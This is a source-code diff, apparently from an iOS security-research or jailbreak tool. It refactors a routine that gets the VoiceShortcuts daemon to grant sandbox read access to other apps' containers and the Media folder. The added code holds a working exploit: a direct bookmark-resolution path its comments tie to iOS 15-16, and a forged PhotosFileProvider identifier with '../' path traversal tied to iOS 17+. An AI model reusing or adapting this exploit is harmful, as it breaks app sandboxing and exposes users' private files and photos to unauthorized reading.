@@ -99,59 +99,14 @@ static bool resolve_carrier(NSString **blob) {
     return true;
 }
 
-void bs_grant(const char *target_cstr) {
-    NSString *target = target_cstr ? [NSString stringWithUTF8String:target_cstr] : nil;
-    if (!target.length) target = @"/private/var/mobile/Containers/Data/Application";
-
-    if (!bs_connect()) {
-        printf("(bs) failed to connect to VoiceShortcuts\n");
-        return;
-    }
-
-    NSString *media = @"/private/var/mobile/Media";
-    NSString *containers = @"/private/var/mobile/Containers";
-    NSString *relative;
-
-    if ([target isEqualToString:media] || [target hasPrefix:[media stringByAppendingString:@"/"]]) {
-        NSString *suffix = target.length > media.length ? [target substringFromIndex:media.length] : @"";
-        relative = [@"../../../../../Media" stringByAppendingString:suffix];
-    } else if ([target hasPrefix:[containers stringByAppendingString:@"/"]]) {
-        relative = [@"../../../../" stringByAppendingString:[target substringFromIndex:containers.length + 1]];
-    } else if ([target isEqualToString:containers]) {
-        relative = @"../../../../Containers";
-    } else {
-        printf("(bs) rejected target (outside Media/Containers)\n");
-        return;
-    }
-
-    int before = access(target.fileSystemRepresentation, R_OK);
-    printf("(bs) target=%s readable=%s relative=%s\n",
-           target.UTF8String, before == 0 ? "true" : "false", relative.UTF8String);
-
-    NSString *blob;
-    if (!resolve_carrier(&blob)) {
-        printf("(bs) carrier not configured\n");
-        return;
-    }
-
-    NSString *fpid = [NSString stringWithFormat:@"fp:/%@/com.apple.mobileslideshow.PhotosFileProvider//%@", blob, relative];
-    printf("(bs) forged fpid: %s\n", fpid.UTF8String);
-
-    uint8_t *forged_bytes = NULL;
-    size_t forged_len = 0;
-    if (!bm_replace_fpid(g_carrier.bytes, g_carrier.length, fpid.UTF8String, &forged_bytes, &forged_len)) {
-        printf("(bs) forge failed\n");
-        return;
-    }
-
-    NSData *forged = [NSData dataWithBytes:forged_bytes length:forged_len];
-    free(forged_bytes);
-
+/// Resolve a bookmark and consume its sandbox extension.
+/// Returns true if the target became readable.
+static bool resolve_and_consume(NSData *bookmark, NSString *target) {
     __block FPSandboxingURLWrapper *wrapper;
     __block NSError *reply_err;
     dispatch_semaphore_t sema = dispatch_semaphore_create(0);
 
-    [g_proxy resolveBookmarkData:forged completion:^(FPSandboxingURLWrapper *w, NSData *unused, NSError *e) {
+    [g_proxy resolveBookmarkData:bookmark completion:^(FPSandboxingURLWrapper *w, NSData *unused, NSError *e) {
         wrapper = w;
         reply_err = e;
         dispatch_semaphore_signal(sema);
@@ -159,12 +114,12 @@ void bs_grant(const char *target_cstr) {
 
     if (dispatch_semaphore_wait(sema, dispatch_time(DISPATCH_TIME_NOW, 8 * NSEC_PER_SEC))) {
         printf("(bs) resolve timed out\n");
-        return;
+        return false;
     }
 
     if (!wrapper) {
         printf("(bs) resolve returned no wrapper: %s\n", reply_err.localizedDescription.UTF8String);
-        return;
+        return false;
     }
 
     NSString *resolved;
@@ -176,7 +131,7 @@ void bs_grant(const char *target_cstr) {
         scope = [wrapper_obj valueForKey:@"scope"];
     } @catch (NSException *x) {
         printf("(bs) wrapper inspection failed: %s\n", x.reason.UTF8String);
-        return;
+        return false;
     }
 
     printf("(bs) wrapper url=%s scope=%lu\n",
@@ -192,4 +147,99 @@ void bs_grant(const char *target_cstr) {
     int after = access(target.fileSystemRepresentation, R_OK);
     printf("(bs) target=%s resolved=%s readable=%s\n",
            target.UTF8String, (resolved ?: @"?").UTF8String, after == 0 ? "true" : "false");
+    return after == 0;
+}
+
+/// Try the direct approach: bookmark the target path and resolve through
+/// VoiceShortcuts. On iOS 15-16 this works without any forge because the
+/// access specifier check was missing. On iOS 17+ the daemon mostly denies
+/// direct bookmarks for protected paths, requiring the PhotosFileProvider forge.
+static bool try_direct_grant(NSString *target) {
+    NSError *err = nil;
+    NSURL *url = [NSURL fileURLWithPath:target];
+    NSData *bookmark = [url bookmarkDataWithOptions:0
+                     includingResourceValuesForKeys:nil
+                                      relativeToURL:nil
+                                              error:&err];
+    if (!bookmark.length) {
+        printf("(bs) direct: bookmark failed: %s\n", err.localizedDescription.UTF8String);
+        return false;
+    }
+
+    printf("(bs) direct: bookmark built (%lu bytes), resolving...\n", (unsigned long)bookmark.length);
+    return resolve_and_consume(bookmark, target);
+}
+
+/// Try the PhotosFileProvider path traversal forge. This works on iOS 17+
+/// by impersonating the Photos provider with a relative traversal path.
+static bool try_forge_grant(NSString *target) {
+    NSString *media = @"/private/var/mobile/Media";
+    NSString *containers = @"/private/var/mobile/Containers";
+    NSString *relative;
+
+    if ([target isEqualToString:media] || [target hasPrefix:[media stringByAppendingString:@"/"]]) {
+        NSString *suffix = target.length > media.length ? [target substringFromIndex:media.length] : @"";
+        relative = [@"../../../../../Media" stringByAppendingString:suffix];
+    } else if ([target hasPrefix:[containers stringByAppendingString:@"/"]]) {
+        relative = [@"../../../../" stringByAppendingString:[target substringFromIndex:containers.length + 1]];
+    } else if ([target isEqualToString:containers]) {
+        relative = @"../../../../Containers";
+    } else {
+        printf("(bs) forge: target outside Media/Containers — not forgeable\n");
+        return false;
+    }
+
+    NSString *blob;
+    if (!resolve_carrier(&blob)) {
+        printf("(bs) forge: carrier not configured\n");
+        return false;
+    }
+
+    NSString *fpid = [NSString stringWithFormat:@"fp:/%@/com.apple.mobileslideshow.PhotosFileProvider//%@", blob, relative];
+    printf("(bs) forge: fpid=%s\n", fpid.UTF8String);
+
+    uint8_t *forged_bytes = NULL;
+    size_t forged_len = 0;
+    if (!bm_replace_fpid(g_carrier.bytes, g_carrier.length, fpid.UTF8String, &forged_bytes, &forged_len)) {
+        printf("(bs) forge: bm_replace_fpid failed\n");
+        return false;
+    }
+
+    NSData *forged = [NSData dataWithBytes:forged_bytes length:forged_len];
+    free(forged_bytes);
+
+    return resolve_and_consume(forged, target);
+}
+
+void bs_grant(const char *target_cstr) {
+    NSString *target = target_cstr ? [NSString stringWithUTF8String:target_cstr] : nil;
+    if (!target.length) target = @"/private/var/mobile/Containers/Data/Application";
+
+    if (!bs_connect()) {
+        printf("(bs) failed to connect to VoiceShortcuts\n");
+        return;
+    }
+
+    int before = access(target.fileSystemRepresentation, R_OK);
+    if (before == 0) {
+        printf("(bs) target already readable: %s\n", target.UTF8String);
+        return;
+    }
+    printf("(bs) target=%s before readable=%s\n",
+           target.UTF8String, before == 0 ? "true" : "false");
+
+    // Strategy 1: direct bookmark resolution (works on iOS 15-16)
+    if (try_direct_grant(target)) {
+        printf("(bs) direct grant succeeded\n");
+        return;
+    }
+
+    // Strategy 2: PhotosFileProvider path traversal forge (works on iOS 17+)
+    printf("(bs) direct grant failed, trying forge...\n");
+    if (try_forge_grant(target)) {
+        printf("(bs) forge grant succeeded\n");
+        return;
+    }
+
+    printf("(bs) all grant strategies failed for %s\n", target.UTF8String);
 }
